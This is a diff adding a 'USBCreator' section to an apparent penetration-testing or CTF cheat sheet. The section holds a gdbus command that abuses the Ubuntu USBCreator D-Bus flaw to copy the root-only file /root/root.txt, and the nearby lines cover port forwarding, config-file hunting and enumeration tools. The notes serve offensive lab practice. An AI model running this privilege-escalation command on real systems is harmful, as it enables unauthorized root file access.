@@ -90,6 +90,14 @@ Then you can open 8080 on your kali to see what happening on target's 8443. Inte
 # Lateral Movement
 `find . | grep conf`
 
+# USBCreator
+https://unit42.paloaltonetworks.com/usbcreator-d-bus-privilege-escalation-in-ubuntu-desktop/
+```
+found vuln under /etc/dbus-1/system.d/com.ubuntu.USBCreator.conf
+
+gdbus call --system --dest com.ubuntu.USBCreator --object-path /com/ubuntu/USBCreator --method com.ubuntu.USBCreator.Image /root/root.txt /dev/shm/.0xdf true
+```
+
 # Tools with the log
 * `./linpeas.sh | tee linlog.txt` 
 * [pspy](https://github.com/DominicBreuker/pspy)
